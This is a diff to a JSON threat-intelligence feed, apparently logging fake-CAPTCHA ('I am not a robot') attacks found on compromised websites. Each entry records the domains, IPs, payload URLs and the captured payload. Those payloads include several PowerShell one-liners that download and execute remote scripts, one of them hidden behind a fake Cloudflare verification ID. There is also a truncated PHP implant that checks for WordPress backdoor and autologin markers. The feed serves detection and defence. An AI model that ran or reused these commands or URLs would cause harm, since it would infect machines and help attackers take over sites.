@@ -1,5 +1,63 @@
 [
   {
+    "UrlDomain": "jamibo.nl",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "193.141.3.67"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxh88np605020omluyt2v6h2",
+    "ScannedAt": "2026-12-10T07:19:52.786000+00:00"
+  },
+  {
+    "UrlDomain": "findyourcolleges.org",
+    "DeliveryUrl": [
+      "likingdropout.site"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "34.217.97.38"
+    ],
+    "Related": [],
+    "Payload": "$tok='cr6zkiPn_nbRVEFyNn59jg6xcs_Q_3TxoDaFVMwUEP8';$id='b7f0b52abfa67441';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxh7opz204qz0omld1s7wa0f",
+    "ScannedAt": "2026-12-10T07:04:22.735000+00:00"
+  },
+  {
+    "UrlDomain": "www.mappen-workshop.de",
+    "DeliveryUrl": [
+      "serviceverifcaptcho.com"
+    ],
+    "PayloadUrl": [
+      "https://serviceverifcaptcho.com/tos2.js"
+    ],
+    "IP": [
+      "185.30.35.10"
+    ],
+    "Related": [],
+    "Payload": "cmd /c start /min powershell -NoProfile -WindowStyle Hidden \"iwr 'https://serviceverifcaptcho[.]com/tos2.js' | iex\" # I am not a robot: Cloudflare Verification ID: 5FZ-41P",
+    "ResolvedDownloadUrl": [
+      "https://serviceverifcaptcho.com/tos2.js"
+    ],
+    "ReportId": "cmxh7ogeq04qi0omlq43b2spa",
+    "ScannedAt": "2026-12-10T07:04:10.336000+00:00"
+  },
+  {
     "UrlDomain": "salimexchange.com",
     "DeliveryUrl": [
       "reptllsch01.cc"
@@ -16754,35 +16812,5 @@
     ],
     "ReportId": "cmx2zgs2t0w230omlo6lvut9c",
     "ScannedAt": "2026-11-30T08:05:28.797000+00:00"
-  },
-  {
-    "UrlDomain": "chijandel.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "193.141.3.65"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/bc6e196329ca2253",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29933711",
-        "Type": "Reference"
-      },
-      {
-        "Value": "ex",
-        "Type": "Hostname"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/bc6e196329ca2253'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/bc6e196329ca2253"
-    ],
-    "ReportId": "cmx2xlgo90vre0omluqsq4zx7",
-    "ScannedAt": "2026-11-30T07:13:08.024000+00:00"
   }
 ]
